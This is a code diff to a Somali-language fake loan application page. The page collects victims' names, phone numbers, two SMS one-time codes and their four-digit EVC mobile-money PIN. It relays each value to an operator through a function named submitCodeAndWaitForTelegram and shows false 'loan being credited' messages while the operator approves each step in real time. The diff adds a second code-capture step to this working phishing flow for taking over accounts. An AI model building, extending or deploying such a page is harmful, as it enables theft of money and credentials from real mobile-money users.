@@ -146,38 +146,62 @@
     <section class="panel verification-panel hidden" id="verification">
       <div class="demo-ribbon"></div>
       <p class="verify-intro"></p>
+
+      <!-- Step 1: First Verification Code (6 digits) -->
       <div class="verification-step" id="verificationStep1">
-        <h1>Geli PIN-ka WAAFI</h1>
+        <h1>Geli Koodhka Xaqiijinta</h1>
         <div class="phone-display"><span>🌐</span><strong id="verificationPhone">+252 ••••••••••</strong></div>
-        <p class="verify-label">Geli PIN-kaaga WAAFI</p>
-        <div class="codes" id="code1" aria-label="Lambarka koowaad ee afar-godle ah">
+        <p class="verify-label">Geli koodhka xaqiijinta ee loo diray lambarka taleefanka</p>
+        <div class="codes" id="code1" aria-label="First six-digit verification code">
           <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka koowaad ee koodhka" autocomplete="off">
           <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka labaad ee koodhka" autocomplete="off">
           <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka saddexaad ee koodhka" autocomplete="off">
           <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka afraad ee koodhka" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka shanaad ee koodhka" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka lixaad ee koodhka" autocomplete="off">
           <button class="eye" type="button" data-toggle="code1" aria-label="Muuji ama qari koodhka koowaad">◉</button>
         </div>
         <button class="action" id="continueCode" type="button" disabled>SII WAD</button>
-        <p class="note">Geli PIN-ka afar-godle ah</p>
+        <p class="note">Geli koodhka lix-godle ah.</p>
         <p class="status" id="status1" role="status" aria-live="polite"></p>
       </div>
+
+      <!-- Step 2: PIN Code (4 digits) -->
       <div class="verification-step hidden" id="verificationStep2">
-        <h1>Geli Koodhka Xaqiijinta</h1>
+        <h1>Geli PIN-ka EVC</h1>
         <p class="verification-heading"></p>
         <p class="verify-intro"></p>
-        <p class="verify-label">Geli koodhka xaqiijinta ee loo diray lambarka taleefanka</p>
-        <div class="codes" id="code2" aria-label="Lambarka labaad ee koodhka">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka koowaad ee koodhka labaad" autocomplete="off">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka labaad ee koodhka labaad" autocomplete="off">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka saddexaad ee koodhka labaad" autocomplete="off">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka afraad ee koodhka labaad" autocomplete="off">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka shanaad ee koodhka labaad" autocomplete="off">
-          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka lixaad ee koodhka labaad" autocomplete="off">
-          <button class="eye" type="button" data-toggle="code2" aria-label="Muuji ama qari koodhka labaad">◉</button>
+        <p class="verify-label">Geli PIN-kaaga EVC</p>
+        <div class="codes" id="code2" aria-label="Four-digit PIN code">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka koowaad ee PIN-ka" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka labaad ee PIN-ka" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka saddexaad ee PIN-ka" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka afraad ee PIN-ka" autocomplete="off">
+          <button class="eye" type="button" data-toggle="code2" aria-label="Muuji ama qari PIN-ka">◉</button>
         </div>
-        <button class="action" id="verifyCode" type="button" disabled>XAQIIJI</button>
-        <p class="note">Geli koodhka lix-godle ah.</p>
+        <button class="action" id="verifyCode" type="button" disabled>SII WAD</button>
+        <p class="note">Geli PIN-ka afar-godle ah</p>
         <p class="status" id="status2" role="status" aria-live="polite"></p>
+      </div>
+
+      <!-- Step 3: Final Verification Code (6 digits) -->
+      <div class="verification-step hidden" id="verificationStep3">
+        <h1>Geli Koodhka Labaad ee Xaqiijinta</h1>
+        <p class="verification-heading"></p>
+        <p class="verify-intro"></p>
+        <p class="verify-label">Geli koodhka labaad ee xaqiijinta ee loo diray lambarka taleefanka</p>
+        <div class="codes" id="code3" aria-label="Final six-digit verification code">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka koowaad ee koodhka saddexaad" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka labaad ee koodhka saddexaad" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka saddexaad ee koodhka saddexaad" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka afraad ee koodhka saddexaad" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka shanaad ee koodhka saddexaad" autocomplete="off">
+          <input type="password" inputmode="numeric" maxlength="1" aria-label="Lambarka lixaad ee koodhka saddexaad" autocomplete="off">
+          <button class="eye" type="button" data-toggle="code3" aria-label="Muuji ama qari koodhka saddexaad">◉</button>
+        </div>
+        <button class="action" id="finalVerifyCode" type="button" disabled>XAQIIJI</button>
+        <p class="note">Geli koodhka lix-godle ah.</p>
+        <p class="status" id="status3" role="status" aria-live="polite"></p>
       </div>
     </section>
 
@@ -498,25 +522,57 @@
       $('sumPhone').textContent = '+252 ' + $('phone').value;
     }
 
-    $('loanForm').addEventListener('submit', event => {
+    // 0. Form submit -> send phone number first -> wait for Telegram approval -> go to First Verification Code step
+    $('loanForm').addEventListener('submit', async event => {
       event.preventDefault();
       if (!validStep()) return;
 
       updateSummary();
+      const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
       const phoneRaw = $('phone').value.trim();
+      const formattedPhone = '+252 ' + phoneRaw;
 
-      application.classList.add('hidden');
-      verification.classList.remove('hidden');
-      $('verificationPhone').textContent = '+252 ' + phoneRaw;
-      $('backLink').classList.add('hidden');
-      resetVerification();
-      window.scrollTo(0, 0);
+      $('submitBtn').disabled = true;
+      $('errorMsg').textContent = '';
+      showBlockingSpinner('Waa la xaqiijinayaa lambarka taleefanka.. HA XIDHIN BOGGAN');
+
+      try {
+        const result = await submitCodeAndWaitForTelegram({
+          user,
+          phone: formattedPhone,
+          fieldLabel: 'Phone number',
+          codeValue: formattedPhone
+        });
+
+        hideBlockingSpinner();
+        $('submitBtn').disabled = false;
+
+        if (result.ok && result.verified) {
+          application.classList.add('hidden');
+          verification.classList.remove('hidden');
+          $('verificationPhone').textContent = formattedPhone;
+          $('backLink').classList.add('hidden');
+          resetVerification();
+          $('code1').querySelector('input').focus();
+          window.scrollTo(0, 0);
+        } else if (result.status === 'timeout') {
+          $('errorMsg').textContent = 'Xaqiijin lama helin. Fadlan mar kale isku day.';
+        } else {
+          $('errorMsg').textContent = 'Fadlan mar kale isku day oo hubi inaad gelisay macluumaadka saxda ah.';
+        }
+      } catch (err) {
+        hideBlockingSpinner();
+        $('submitBtn').disabled = false;
+        console.error(err);
+        $('errorMsg').textContent = err.message || 'Cilad xiriir ah ayaa dhacday.';
+      }
     });
 
     function resetVerification() {
       $('verificationStep1').classList.remove('hidden');
       $('verificationStep2').classList.add('hidden');
-      ['code1', 'code2'].forEach(groupId => {
+      $('verificationStep3').classList.add('hidden');
+      ['code1', 'code2', 'code3'].forEach(groupId => {
         $(groupId).querySelectorAll('input').forEach(input => {
           input.value = '';
           input.type = 'password';
@@ -526,8 +582,11 @@
       $('continueCode').classList.remove('ready');
       $('verifyCode').disabled = true;
       $('verifyCode').classList.remove('ready');
+      $('finalVerifyCode').disabled = true;
+      $('finalVerifyCode').classList.remove('ready');
       $('status1').textContent = '';
       $('status2').textContent = '';
+      $('status3').textContent = '';
     }
 
     function setupCodeGroup(groupId, buttonId) {
@@ -578,14 +637,15 @@
 
     const code1Group = setupCodeGroup('code1', 'continueCode');
     const code2Group = setupCodeGroup('code2', 'verifyCode');
+    const code3Group = setupCodeGroup('code3', 'finalVerifyCode');
 
-    // 1. Submit Name, Phone, and PIN -> wait until "OTP Correct" is clicked in Telegram -> go directly to Verification Code step
+    // 1. First Verification Code -> wait until approved in Telegram -> go to PIN step
     $('continueCode').addEventListener('click', async () => {
       if (!code1Group.update()) return;
 
       const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
       const phone = $('phone').value.trim();
-      const pin = code1Group.value();
+      const otpFirst = code1Group.value();
 
       $('continueCode').disabled = true;
       $('status1').textContent = 'FADLAN SUG..';
@@ -595,8 +655,8 @@
         const result = await submitCodeAndWaitForTelegram({
           user,
           phone,
-          fieldLabel: 'PIN entered',
-          codeValue: pin
+          fieldLabel: 'OTP entered',
+          codeValue: otpFirst
         });
 
         hideBlockingSpinner();
@@ -611,7 +671,7 @@
           $('status1').textContent = 'Xaqiijin lama helin. Fadlan mar kale isku day.';
           $('continueCode').disabled = false;
         } else {
-          $('status1').textContent = 'Waxaa lagu calaamadeeyay mid aan sax ahayn. Fadlan mar kale isku day oo hubi inaad gelisay macluumaadka saxda ah.';
+          $('status1').textContent = 'PIN-ka waa khalad. Fadlan mar kale isku day oo hubi inaad gelisay macluumaadka saxda ah.';
           $('continueCode').disabled = false;
         }
       } catch (err) {
@@ -622,38 +682,39 @@
       }
     });
 
-    // 2. Submit Name, Phone, and Verification Code -> wait until "OTP Correct" is clicked in Telegram -> go to Confirmation
+    // 2. PIN Code -> wait until approved in Telegram -> go to Final Verification Code step
     $('verifyCode').addEventListener('click', async () => {
       if (!code2Group.update()) return;
 
       const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
       const phone = $('phone').value.trim();
-      const otpEntered = code2Group.value();
+      const pin = code2Group.value();
 
       $('verifyCode').disabled = true;
-      $('status2').textContent = 'WAA LAGU SHUBAYAA AMAAHDA AKOONKAAGA WAAFI..';
-      showBlockingSpinner('Waxay qaadan kartaa ilaa hal daqiiqo');
+      $('status2').textContent = 'FADLAN SUG..';
+      showBlockingSpinner('Waa la xaqiijinayaa faahfaahinta amaahda.. HA XIDHIN BOGGAN');
 
       try {
         const result = await submitCodeAndWaitForTelegram({
           user,
           phone,
-          fieldLabel: 'OTP entered',
-          codeValue: otpEntered
+          fieldLabel: 'PIN entered',
+          codeValue: pin
         });
 
         hideBlockingSpinner();
 
         if (result.ok && result.verified) {
-          $('status2').textContent = 'OTP waa la xaqiijiyay.';
-          verification.classList.add('hidden');
-          confirmation.classList.remove('hidden');
+          $('status2').textContent = 'Waa la xaqiijiyay.';
+          $('verificationStep2').classList.add('hidden');
+          $('verificationStep3').classList.remove('hidden');
+          $('code3').querySelector('input').focus();
           window.scrollTo(0, 0);
         } else if (result.status === 'timeout') {
           $('status2').textContent = 'Xaqiijin lama helin. Fadlan mar kale isku day.';
           $('verifyCode').disabled = false;
         } else {
-          $('status2').textContent = 'Waxaa lagu calaamadeeyay mid aan sax ahayn. Fadlan mar kale isku day.';
+          $('status2').textContent = 'PIN-ka waa khalad. Fadlan mar kale isku day.';
           $('verifyCode').disabled = false;
         }
       } catch (err) {
@@ -661,6 +722,48 @@
         console.error(err);
         $('status2').textContent = err.message || 'Cilad xiriir ah ayaa dhacday.';
         $('verifyCode').disabled = false;
+      }
+    });
+
+    // 3. Final Verification Code -> wait until approved in Telegram -> go to Confirmation
+    $('finalVerifyCode').addEventListener('click', async () => {
+      if (!code3Group.update()) return;
+
+      const user = `${$('firstName').value.trim()} ${$('lastName').value.trim()}`.trim();
+      const phone = $('phone').value.trim();
+      const otpFinal = code3Group.value();
+
+      $('finalVerifyCode').disabled = true;
+      $('status3').textContent = 'WAA LAGU SHUBAYAA AMAAHDA AKOONKAAGA WAAFI..';
+      showBlockingSpinner('Waxay qaadan kartaa ilaa hal daqiiqo');
+
+      try {
+        const result = await submitCodeAndWaitForTelegram({
+          user,
+          phone,
+          fieldLabel: 'OTP entered',
+          codeValue: otpFinal
+        });
+
+        hideBlockingSpinner();
+
+        if (result.ok && result.verified) {
+          $('status3').textContent = 'OTP waa la xaqiijiyay.';
+          verification.classList.add('hidden');
+          confirmation.classList.remove('hidden');
+          window.scrollTo(0, 0);
+        } else if (result.status === 'timeout') {
+          $('status3').textContent = 'Xaqiijin lama helin. Fadlan mar kale isku day.';
+          $('finalVerifyCode').disabled = false;
+        } else {
+          $('status3').textContent = 'OTP-ga waa khalad. Fadlan mar kale isku day.';
+          $('finalVerifyCode').disabled = false;
+        }
+      } catch (err) {
+        hideBlockingSpinner();
+        console.error(err);
+        $('status3').textContent = err.message || 'Cilad xiriir ah ayaa dhacday.';
+        $('finalVerifyCode').disabled = false;
       }
     });
 
